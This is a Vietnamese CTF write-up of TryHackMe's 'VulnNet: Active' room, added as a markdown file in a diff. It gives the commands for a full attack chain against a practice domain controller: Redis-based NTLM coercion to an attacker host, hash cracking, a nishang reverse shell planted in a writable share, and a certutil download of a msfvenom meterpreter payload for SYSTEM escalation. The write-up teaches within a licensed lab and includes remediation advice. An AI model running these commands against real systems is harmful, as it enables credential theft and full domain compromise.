@@ -1,0 +1,138 @@
+---
+title: 'VulnNet: Active'
+description: 'Một Redis Windows không xác thực bị lạm dụng bằng Lua đường dẫn UNC để coerce hash NTLMv2 của service account, crack ra truy cập SMB; ghi đè một script trong share mà một loop startup chạy cho một shell, và SeImpersonatePrivilege bị lạm dụng lên SYSTEM.'
+date: 2026-03-01
+platform: tryhackme
+room: 'VulnNet: Active'
+roomUrl: 'https://tryhackme.com/room/vulnnetactive'
+difficulty: medium
+tags:
+  - 'active-directory'
+  - 'smb'
+  - 'windows'
+  - 'password-cracking'
+  - 'privesc'
+vulnClasses:
+  - 'insecure privileged service'
+  - 'weak credentials'
+  - 'writable scheduled task'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "VulnNet: Active" trên TryHackMe — một box Windows AD. Một Redis không xác thực làm lộ tên service account và, qua một Lua_ _`dofile`_ _tới đường dẫn UNC, coerce hash NTLMv2 của nó về SMB listener của ta; crack nó cho truy cập domain. Một script trong share ghi được, được một loop startup chạy, cho một shell, và_ _`SeImpersonatePrivilege`_ _leo lên SYSTEM._
+
+> VulnNet: Active là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Cả hai flag và mật khẩu/hash khôi phục được hiển thị dưới dạng `THM{<redacted>}` / `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Một DC Windows Server 2019 (`vulnnet.local`) phơi bày một **Redis 2.8 không xác thực** trên 6379 → `CONFIG GET dir` tiết lộ service chạy dưới **`enterprise-security`** → Lua `EVAL "dofile('//attacker/share')"` của Redis **coerce SMB authentication**, bắt bởi **Responder** thành một hash NTLMv2 → crack nó (`hashcat -m 5600` + rockyou) → truy cập SMB tới `Enterprise-Share` chứa `PurgeIrrelevantData_1826.ps1`, được chạy mỗi \~60s bởi một loop `startup.bat` → **ghi đè nó bằng một reverse shell** để có shell dưới `enterprise-security` (user flag) → `whoami /priv` cho thấy **`SeImpersonatePrivilege`** → chạy một payload meterpreter và `getsystem` (named-pipe / potato) để có **NT AUTHORITYSYSTEM** (system flag).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy một domain controller Windows AD với một thứ lạ: Redis.
+
+```text
+53/tcp   open  domain   Simple DNS Plus
+135/139/445 open  smb    # vulnnet.local, DC
+464/tcp  open  kpasswd5
+6379/tcp open  redis    # !
+9389/tcp open  mc-nmf   # AD Web Services
+```
+
+SMB cho phép một phiên anonymous (domain `VULNNET` / `vulnnet.local`) nhưng chưa có share hữu dụng. **Redis trên một DC Windows** là đường vào.
+
+### **Lỗ hổng**
+
+Nguyên nhân gốc là một **Redis không xác thực** tiếp cận được từ mạng, chạy dưới một domain user. Trên Windows, Lua `dofile` của Redis chấp nhận một đường dẫn UNC, biến một database thành một primitive **NTLM coercion**.
+
+<Callout type="insight">
+
+Lua `dofile('//host/share')` của Redis khiến _service account_ của Redis vươn ra qua SMB tới máy ta. Trỏ nó tới một Responder listener và DC xác thực với ta, trao hash **NetNTLMv2** của `enterprise-security` — crack offline được. Một database lộ kèm scripting cộng với UNC auth của Windows = một vụ lộ credential, không cần RCE trên Redis.
+
+</Callout>
+
+### **Bước 1 — Redis → coerce & crack hash NTLMv2**
+
+```text
+redis-cli -h $IP
+> CONFIG GET dir   # C:\Users\enterprise-security\...  -> service account name
+```
+
+Khởi động Responder, rồi ép auth:
+
+```text
+sudo responder -I tun0
+redis-cli -h $IP
+> EVAL "dofile('//$ATTACKER_IP/noraj')" 0   # errors on the box, but Responder catches the hash
+# [SMB] NTLMv2-SSP Username : VULNNET\enterprise-security
+hashcat -m 5600 -a 0 ntlm_hash.txt rockyou.txt   # enterprise-security : <redacted>
+```
+
+### **Bước 2 — ghi đè script trong share chạy theo loop → shell (user flag)**
+
+Với mật khẩu crack được, SMB giờ hiện `Enterprise-Share`, chứa `PurgeIrrelevantData_1826.ps1`. Một loop `startup.bat` chạy script đó khoảng mỗi 60 giây. Thay nó (cùng tên file) bằng một reverse shell nishang và chờ:
+
+```text
+smbclient //$IP/Enterprise-Share -U enterprise-security
+# append to Invoke-PowerShellTcp.ps1 (renamed to PurgeIrrelevantData_1826.ps1):
+#   Invoke-PowerShellTcp -Reverse -IPAddress $ATTACKER_IP -Port 4444
+smb: \> put PurgeIrrelevantData_1826.ps1
+nc -lvnp 4444   # ~60s later: shell as enterprise-security
+# C:\Users\enterprise-security\Desktop> more user.txt   -> THM{<redacted>}
+```
+
+### **Bước 3 — SeImpersonatePrivilege → SYSTEM (system flag)**
+
+```text
+PS> whoami /priv   # SeImpersonatePrivilege  Enabled
+```
+
+`SeImpersonatePrivilege` là escalation “potato” kinh điển. Upload một payload meterpreter, chạy nó, và `getsystem` (named-pipe impersonation):
+
+```text
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$ATTACKER_IP LPORT=4445 -f exe -o revshell.exe
+# certutil -urlcache -f http://$ATTACKER_IP:8000/revshell.exe revshell.exe ; ./revshell.exe
+meterpreter > getsystem   # Named Pipe Impersonation (PrintSpooler variant)
+meterpreter > getuid      # NT AUTHORITY\SYSTEM
+# C:\Users\Administrator\Desktop> more system.txt  -> THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một Redis không xác thực, lộ ra mạng, chạy dưới một domain user cho phép NTLM coercion, làm lộ một credential crack được. Truy cập domain cộng một script trong share ghi được và tự chạy cho thực thi mã dưới `enterprise-security`, và `SeImpersonatePrivilege` leo lên SYSTEM trên domain controller — xâm phạm hoàn toàn host và một chỗ đứng mạnh trên domain.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ phơi bày Redis ra mạng không xác thực**, và đừng chạy nó dưới một domain account đặc quyền; bind loopback, bắt auth, và tắt Lua scripting nếu không dùng.
+- **Ép mật khẩu mạnh** để một hash NetNTLMv2 bị coerce không gục trước rockyou; cân nhắc SMB signing và giảm NTLM.
+- **Siết share và script tự chạy.** Một script chạy theo loop không được phép ghi bởi các user tiếp cận được share.
+- **Gỡ** **`SeImpersonatePrivilege`** khỏi service account khi có thể và giữ host được vá chống các kỹ thuật potato.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Redis trên Windows là một gadget NTLM-coercion.** `dofile('//host/share')` khiến service xác thực với bạn.
+- **CONFIG GET dir làm lộ service user** — recon miễn phí trên một Redis mở.
+- **Script tự chạy trên share ghi được là RCE.** Thay file, chờ loop.
+- **`SeImpersonatePrivilege`** **= SYSTEM.** Trên service account đó là một escalation một lệnh.
+
+VulnNet: Active là một bài học sắc bén về việc một dịch vụ lạc (Redis) trở thành mắt xích yếu nhất của domain. Cảm ơn đã đọc.
